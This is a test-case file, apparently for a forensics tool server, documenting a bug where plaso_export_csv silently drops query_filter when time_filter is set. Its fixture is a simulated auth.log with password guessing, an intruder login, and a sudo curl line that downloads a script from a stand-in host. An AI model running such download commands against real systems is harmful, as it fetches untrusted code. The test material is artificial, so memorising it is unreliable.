@@ -1,0 +1,111 @@
+# Matrix case P2049-233 (was P2062-036): plaso_export_csv documents query_filter as an
+# "additional psort query filter expression", but builds the command with
+# `if time_filter: cmd.append(time_filter) elif query_filter: ...`, so when
+# both are given query_filter is dropped and the CSV holds every event in the
+# time window. Nothing in the call says so.
+# plaso 20261027 in the image runs for real. trudi calls it by its SIFT names
+# (log2timeline.py, psort.py); the image installs them as log2timeline and
+# psort, so ${STUBS}/psort.py only execs /usr/local/bin/psort. The storage
+# file is made in the first batch_run with the real log2timeline.
+# Evidence: /var/log/auth.log of a web server (Debian syslog format, mtime
+# 2024-10-28 08:03 UTC so plaso dates the lines to 2024): cron sessions, a
+# password guess and login from 185.220.101.33 on 2024-10-27, a sudo curl of
+# a script, and a key login the next day. plaso parses 11 events from it
+# (2 SSH logins) plus the file's stat times.
+case_id: P2049-233
+problem: P2049
+server: trudi
+variant: trudi-88fbca7-fastmcp3
+commit: 88fbca78186b6a0ca40423cf5e37a9dc46ae051e
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "슈퍼 타임라인은 크기 때문에 사건 시간대와 관심 이벤트 종류를 함께 걸어 내보내는 것이 보통이다. 도구 설명도 두 인자를 함께 쓸 수 있는 것처럼 적는다."
+coverage: "partial: the export runs as a background job; the PoC waits for psort to finish and reads the CSV, but does not poll misc_job_status (the runner cannot pass the job_id from one step to the next)"
+coverage_ko: "내보내기는 백그라운드 작업으로 돈다. PoC는 psort가 끝나기를 기다려 CSV를 읽었다. 러너가 앞 단계의 job_id를 다음 단계에 넘기지 못해 `misc_job_status`의 최종 결과는 보지 않았다."
+summary: "plaso_export_csv with time_filter for 2024-10-27 and query_filter \"data_type == 'syslog:ssh:login'\" drops the query filter and writes every event of that day (cron sessions, failed passwords, a sudo curl) instead of the one SSH login; putting both conditions in time_filter gives the one row."
+summary_ko: "plaso 타임라인을 날짜 조건과 SSH 로그인 조건으로 함께 내보냈다. 서버는 SSH 조건을 버리고 그날 이벤트를 모두 CSV로 썼다. 원래는 1줄이어야 한다."
+symptom_ko: "`plaso_export_csv`는 `time_filter`가 있으면 `query_filter`를 psort에 넘기지 않는다. 그래서 2024-10-27 하루의 이벤트가 모두 CSV에 들어간다. cron 세션과 sudo 명령처럼 SSH 로그인이 아닌 줄도 섞인다. 조건을 버렸다는 안내는 없다."
+expected_ko: "설명대로 두 조건을 AND로 묶어 psort에 넘겨야 한다. 함께 쓸 수 없다면 오류로 알려야 한다."
+impact_ko: "모델은 CSV의 줄을 모두 SSH 로그인으로 볼 수 있다. 실패한 암호 시도와 cron 세션까지 로그인 건수로 셀 수 있다."
+setup_ko: "웹 서버의 /var/log/auth.log를 넣고 plaso 타임라인으로 만들었다. 2024-10-27에 185.220.101.33의 암호 추측과 로그인, sudo로 받은 스크립트, cron 세션이 있다."
+env:
+  PATH: ${STUBS}:${PATH}
+stubs:
+  - name: psort.py
+    text: |
+      #!/bin/sh
+      # SIFT installs plaso's psort as psort.py; the image has it as psort.
+      exec /usr/local/bin/psort "$@"
+fixture:
+  - path: analysis/.keep
+    root: db
+    text: ""
+  - path: exports
+    root: db
+    dir: true
+  - path: web01/var/log/auth.log
+    mtime: "2024-10-28T08:03:00Z"
+    text: |
+      Oct 26 23:58:01 web01 CRON[2210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+      Oct 26 23:58:01 web01 CRON[2210]: pam_unix(cron:session): session closed for user root
+      Oct 27 02:11:04 web01 sshd[3101]: Failed password for invalid user admin from 185.220.101.33 port 50122 ssh2
+      Oct 27 02:11:09 web01 sshd[3101]: Failed password for invalid user admin from 185.220.101.33 port 50122 ssh2
+      Oct 27 02:14:51 web01 sshd[3188]: Accepted password for deploy from 185.220.101.33 port 50388 ssh2
+      Oct 27 02:14:51 web01 sshd[3188]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Oct 27 02:15:30 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -fsSL http://update-cdn.example.net/i.sh -o /tmp/i.sh
+      Oct 27 02:16:02 web01 CRON[3230]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+      Oct 27 02:16:02 web01 CRON[3230]: pam_unix(cron:session): session closed for user root
+      Oct 27 03:00:01 web01 CRON[3301]: pam_unix(cron:session): session opened for user www-data(uid=33) by (uid=0)
+      Oct 28 08:02:44 web01 sshd[4410]: Accepted publickey for ops from 10.0.0.15 port 52011 ssh2: ED25519 SHA256:Zb2w6m5Yb1i7Q0p0a1Fh0M8x2R3n9cJ4tX6uS1vK7qE
+steps:
+  - tool: misc_start_execution_log
+    note_ko: "준비: 사건 trace를 연다"
+    args:
+      case_id: P2062-036
+      output_path: ${DB_DIR}/analysis/trace.json
+      case_dir: ${DB_DIR}
+      launch_dashboard: false
+  - tool: misc_batch_run
+    note_ko: "준비: auth.log로 plaso 타임라인을 만든다"
+    args:
+      tool_calls:
+        - cmd: ["log2timeline", "--status_view", "none", "--storage-file", "${DB_DIR}/analysis/web01.plaso", "${EVIDENCE}/web01/var/log/auth.log"]
+    timeout_s: 300
+  - tool: plaso_export_csv
+    note_ko: "결함 호출: 날짜와 SSH 로그인 조건으로 함께 내보낸다"
+    args:
+      storage_file: ${DB_DIR}/analysis/web01.plaso
+      output_csv: ${DB_DIR}/exports/ssh_logins_20241027.csv
+      time_filter: "date > '2024-10-27 00:00:00' AND date < '2024-10-28 00:00:00'"
+      query_filter: "data_type == 'syslog:ssh:login'"
+  - tool: plaso_export_csv
+    note_ko: "비교 호출: 두 조건을 time_filter 하나에 함께 적는다"
+    args:
+      storage_file: ${DB_DIR}/analysis/web01.plaso
+      output_csv: ${DB_DIR}/exports/ssh_logins_20241027_and.csv
+      time_filter: "date > '2024-10-27 00:00:00' AND date < '2024-10-28 00:00:00' AND data_type == 'syslog:ssh:login'"
+  - tool: misc_batch_run
+    note_ko: "준비: 두 내보내기 작업이 끝나기를 기다린다"
+    args:
+      tool_calls:
+        - cmd: ["sh", "-c", "sleep 3; for i in $(seq 120); do ps -eo args | grep -q '[p]sort' || break; sleep 1; done"]
+    timeout_s: 180
+  - tool: read_output
+    note_ko: "확인 호출: SSH 로그인만 담겼어야 할 CSV를 읽는다"
+    args:
+      path: ${DB_DIR}/exports/ssh_logins_20241027.csv
+      columns: date,time,sourcetype,desc
+expect:
+  - step: 3
+    note_ko: "내보내기 작업이 성공으로 접수된다"
+    regex: '^\{"success": true, "status": "(queued|running)", "job_id": "plaso_export_csv-'
+  - step: 6
+    note_ko: "SSH 로그인만 있어야 할 CSV에 sudo 명령과 cron 세션이 섞여 있다"
+    regex: 'Command: /usr/bin/curl[\s\S]*pam_unix\(cron:session\)'
+  - file_regex: ${DB_DIR}/exports/ssh_logins_20241027.csv
+    note_ko: "CSV에 실패한 암호 시도도 들어 있다"
+    pattern: 'Unsuccessful connection of user: admin'
+  - file_regex: ${DB_DIR}/exports/ssh_logins_20241027_and.csv
+    note_ko: "두 조건을 함께 넘기면 SSH 로그인 1줄만 나온다"
+    pattern: '\A[^\n]*\n10/27/2024,02:14:51,[^\n]*Successful login of user: deploy[^\n]*\n\Z'
